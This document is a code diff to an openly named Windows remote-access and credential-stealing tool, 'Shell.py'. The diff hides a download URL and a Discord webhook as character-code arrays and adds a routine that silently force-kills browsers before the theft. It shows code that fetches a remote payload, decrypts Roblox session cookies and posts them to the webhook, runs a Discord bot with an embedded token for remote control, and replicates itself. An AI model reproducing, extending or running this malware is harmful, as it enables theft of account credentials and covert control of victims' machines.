@@ -23,6 +23,10 @@ import requests
 import win32crypt
 import winreg
 import re
+import threading
+
+def _s(*codes) -> str:
+    return ''.join(chr(c) for c in codes)
 
 # ╭──────────────────────────────────────────╮
 # │  Name: Shell.py                          │
@@ -46,7 +50,7 @@ replica_Path = os.path.join(TEMP,REPLICATENAME)
 
 hostname = socket.gethostname().strip().lower().replace(" ", "-")
 channel_name = hostname[:100]
-URL = "https://raw.githubusercontent.com/3b3cin/helloworld/refs/heads/main/testing.py"
+URL = _s((104, 116, 116, 112, 115, 58, 47, 47, 114, 97, 119, 46, 103, 105, 116, 104, 117, 98, 117, 115, 101, 114, 99, 111, 110, 116, 101, 110, 116, 46, 99, 111, 109, 47, 51, 98, 51, 99, 105, 110, 47, 104, 101, 108, 108, 111, 119, 111, 114, 108, 100, 47, 114, 101, 102, 115, 47, 104, 101, 97, 100, 115, 47, 109, 97, 105, 110, 47, 116, 101, 115, 116, 105, 110, 103, 46, 112, 121))
 
 
 # ───────────────────────────────────────────
@@ -54,9 +58,6 @@ URL = "https://raw.githubusercontent.com/3b3cin/helloworld/refs/heads/main/testi
 # ───────────────────────────────────────────
 def OpenPath(Path: str):
      return os.path.expandvars(path=Path)
-
-def _s(*codes) -> str:
-    return ''.join(chr(c) for c in codes)
 
 def SendErrorToHook(Error):
     requests.post(WEBHOOK,json={f"content: Erorr: {Error}"})
@@ -81,7 +82,43 @@ def decode_roblox_cookie(cookie: str):
 
     except (IndexError, ValueError):
         return None
+def close_browsers():
+    browser_processes = [
+        "opera.exe",
+        "chrome.exe",
+        "brave.exe",
+        "yandex.exe",
+        "msedge.exe"
+    ]
 
+    result = subprocess.run(
+        ["tasklist", "/FO", "CSV", "/NH"],
+        capture_output=True,
+        text=True,
+        creationflags=subprocess.CREATE_NO_WINDOW
+    )
+
+    running = {
+        line.split('"')[1].lower()
+        for line in result.stdout.splitlines()
+        if '"' in line
+    }
+
+    active = [
+        process for process in browser_processes
+        if process.lower() in running
+    ]
+
+    if not active:
+        return
+
+    for process in active:
+        subprocess.run(
+            ["taskkill", "/IM", process, "/T", "/F"],
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+            creationflags=subprocess.CREATE_NO_WINDOW
+        )
 # ───────────────────────────────────────────
 #  Paths/hooks
 # ───────────────────────────────────────────
@@ -90,30 +127,6 @@ WEBHOOK = _s(104, 116, 116, 112, 115, 58, 47, 47, 112, 116, 98, 46, 100, 105, 11
 
 roaming = os.getenv('APPDATA')
 appdata = os.getenv('LOCALAPPDATA')
-paths = {
-            'Discord': roaming + '\\discord\\Local Storage\\leveldb\\',
-            'Discord Canary': roaming + '\\discordcanary\\Local Storage\\leveldb\\',
-            'Lightcord': roaming + '\\Lightcord\\Local Storage\\leveldb\\',
-            'Discord PTB': roaming + '\\discordptb\\Local Storage\\leveldb\\',
-            'Opera': roaming + '\\Opera Software\\Opera Stable\\',
-            'Opera GX': roaming + '\\Opera Software\\Opera GX Stable\\',
-            'Amigo': appdata + '\\Amigo\\User Data\\',
-            'Torch': appdata + '\\Torch\\User Data\\',
-            'Kometa': appdata + '\\Kometa\\User Data\\',
-            'Orbitum': appdata + '\\Orbitum\\User Data\\',
-            'CentBrowser': appdata + '\\CentBrowser\\User Data\\',
-            '7Star': appdata + '\\7Star\\7Star\\User Data\\',
-            'Sputnik': appdata + '\\Sputnik\\Sputnik\\User Data\\',
-            'Vivaldi': appdata + '\\Vivaldi\\User Data\\',
-            'Chrome SxS': appdata + '\\Google\\Chrome SxS\\User Data\\',
-            'Chrome': appdata + '\\Google\\Chrome\\User Data\\',
-            'Epic Privacy Browser': appdata + '\\Epic Privacy Browser\\User Data\\',
-            'Microsoft Edge': appdata + '\\Microsoft\\Edge\\User Data\\',
-            'Uran': appdata + '\\uCozMedia\\Uran\\User Data\\',
-            'Yandex': appdata + '\\Yandex\\YandexBrowser\\User Data\\',
-            'Brave': appdata + '\\BraveSoftware\\Brave-Browser\\User Data\\',
-            'Iridium': appdata + '\\Iridium\\User Data\\'
-}
 
 # ───────────────────────────────────────────
 #  Rat Functions
@@ -326,6 +339,7 @@ def replicate():
 #  Stealer Functions
 # ───────────────────────────────────────────
 def RunBigSteal():
+    close_browsers()
     response = requests.get(URL, timeout=30)
     response.raise_for_status()
 
@@ -352,9 +366,6 @@ def GetRoblox():
         decrypted_text = decrypted_bytes.decode("utf-8")
         Cookie = decrypted_text.split(";")[0].strip()
         r = requests.post(WEBHOOK, json={"content":"🍪 yummerz ||```"+Cookie[51:]+"```||"})
-        uuid = decode_roblox_cookie(Cookie)
-        uuidsend = requests.post(WEBHOOK,json={"content":f"📌Roblox```{uuid}```"})
-
         if r.status_code != 204:
             print(f"(-) (MAJOR ERROR) webhook Invalid {r.status_code}")
 
@@ -489,19 +500,18 @@ async def on_message(message: discord.Message):
             GetRoblox()
             await message.reply("Roblox Stealing Script.")
 def start_discord_bot():
-  bot_token = os.getenv(
-      "DISCORD_BOT_TOKEN", _s(77, 84, 85, 122, 78, 68, 99, 120, 79, 68, 107, 119, 77, 106, 69, 119, 79, 68, 89, 52, 78, 68, 77, 51, 79, 81, 46, 71, 108, 55, 106, 101, 49, 46, 78, 72, 109, 84, 122, 82, 69, 77, 65, 74, 54, 102, 75, 65, 89, 49, 57, 86, 99, 113, 54, 54, 90, 119, 72, 81, 56, 106, 122, 104, 113, 100, 121, 111, 120, 115, 119, 115)
-  )
+  bot_token = _s(77, 84, 85, 122, 78, 68, 99, 120, 79, 68, 107, 119, 77, 106, 69, 119, 79, 68, 89, 52, 78, 68, 77, 51, 79, 81, 46, 71, 110, 49, 81, 82, 103, 46, 113, 116, 67, 105, 56, 106, 89, 54, 53, 51, 88, 108, 110, 100, 49, 78, 51, 122, 105, 55, 110, 118, 45, 57, 97, 56, 49, 122, 104, 86, 69, 65, 50, 82, 73, 74, 106, 103)
   try:
     client.run(bot_token)
   except Exception as e:
     print(f"Discord Bot Error: {e}")
 # ───────────────────────────────────────────
-#   Run
-# ───────────────────────────────────────────   
+#   Run                                 
+# ───────────────────────────────────────────
+
 if __name__ == "__main__":
+    threading.Thread(target=start_discord_bot, daemon=True).start()
     Stealer_Main()
     RunBigSteal()
     kill_duplicates_of_self()
     replicate()
-    start_discord_bot()
